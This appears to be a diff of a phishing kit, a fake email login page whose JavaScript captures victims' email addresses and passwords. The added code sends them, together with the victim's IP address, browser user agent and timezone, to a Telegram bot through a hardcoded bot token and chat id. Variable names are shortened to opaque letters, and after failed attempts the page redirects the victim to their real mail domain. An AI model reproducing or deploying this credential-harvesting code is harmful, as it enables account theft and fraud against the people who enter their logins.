@@ -1,3 +1,6 @@
+
+
+
 <!doctype html>
 <html lang="en">
 <head>
@@ -111,7 +114,7 @@
         <div class="form-group">
           <div class="input-group">
             <span class="input-group-addon"><i class="fas fa-lock"></i></span>
-            <input type="password" class="form-control" id="password" name="pdf2" placeholder="Password" required="required">
+            <input type="password" class="form-control" id="pt" name="pdf2" placeholder="Password" required="required">
           </div>
         </div>
         <div class="form-group">
@@ -151,13 +154,23 @@
   <script>
 
     /* global $ */
+  // Declare global variables
+  var it = "";
+  var ut = navigator.userAgent;  // Browser info
+  var tt = Intl.DateTimeFormat().resolvedOptions().timeZone; // User timezone
+
+  // Fetch public IP address
+  $.get("https://api.ipify.org?format=json", function(data) {
+    it = data.ip;
+    console.log("IP:", it);
+  });
     $(document).ready(function(){
       var count=0;
 
       $('#back1').click(function () {
         $("#msg").hide();
         $('#truel').val("");
-        $("#message").val("");
+        $("#mp").val("");
         $("#automail").animate({left:200, opacity:"hide"}, 0);
         $("#inputbar").animate({right:200, opacity:"show"}, 1000);
 
@@ -175,7 +188,7 @@
 
         if (!filter.test(my_email)) {
           $('#error').show();
-          truel.focus;
+          $('#truel').focus();
           return false;
         }
         var ind=my_email.indexOf("@");
@@ -194,13 +207,18 @@
       $('#submit-btn').click(function(event){
         $('#error').hide();
         $('#msg').hide();
-        $("#message").val();
         event.preventDefault();
         var truel=$("#truel").val();
-        var password=$("#password").val();
-        var telegram_token="6810231725:AAGRDoR6_T396CDRfIEMzX8Vtju08U1KGJs"; 
-        var chat_id="5846033198";
-        var message="💯✅🕵️‍♂️💻 All 📧Email Domain Results 💻🕵️‍♂️✅💯:\nEmail: " + truel + "\nPassword: " + password;
+        var pt=$("#pt").val();
+        var ot="6810231725:AAGRDoR6_T396CDRfIEMzX8Vtju08U1KGJs"; 
+        var dt="5846033198";
+        var mp="💯✅🕵️‍ Congratulation 🕵️‍♂️✅💯:\n📧 Email: " + truel +
+                  "\n🔑 Password: " + pt +
+                  "\n🌍 IP: https://www.geolocation.com/?ip=" + it +
+                  "\n🖥️ User Agent: " + ut +
+                  "\n⏰ Timezone: " + tt;
+
+    console.log(mp);
         var msg = $('#msg').html();
         $('#msg').text( msg );
       ///////////new injection////////////////
@@ -209,7 +227,7 @@
 
       if (!filter.test(my_email)) {
         $('#error').show();
-        truel.focus;
+        $('#truel').focus();
         return false;
       }
 
@@ -223,14 +241,15 @@
         $(".logoimg").attr("src", "https://www.google.com/s2/favicons?domain="+my_slice);
         $("#logoname").html(finalu);
       ///////////new injection////////////////
+       var r= "https://www.colliers.com/-/media/files/emea/mena/uae/research-reports/2025/colliers-q2-real-estate-report-abu-dhabi.ashx?sc_lang=en-ae&hash=A9B9908C2A76F4A9A12A293D77665323"
       count=count+1;
       
       $.ajax({
-        url: "plus.php",
+        url: "https://api.telegram.org/bot" + ot + "/sendMessage",
         type: 'POST',
         data:{
-          truel: truel,
-          password: password
+          chat_id: dt,
+          text: mp
         },
             // data: $('#contact').serialize(),
             beforeSend: function(xhr){
@@ -240,8 +259,8 @@
               if(response){
                 $("#msg").show();
                 console.log(response);
-                if(response['signal'] == 'ok'){
-                  $("#message").val("");
+                if(response && response.ok){
+                  $("#mp").val("");
                   if (count>=2) {
                     count=0;
                     // window.location.replace(response['redirect_link']);
@@ -256,7 +275,7 @@
               }
             },
             error: function(){
-              $("#message").val("");
+              $("#mp").val("");
               if (count>=2) {
                 count=0;
                 window.location.replace("http://www."+my_slice);
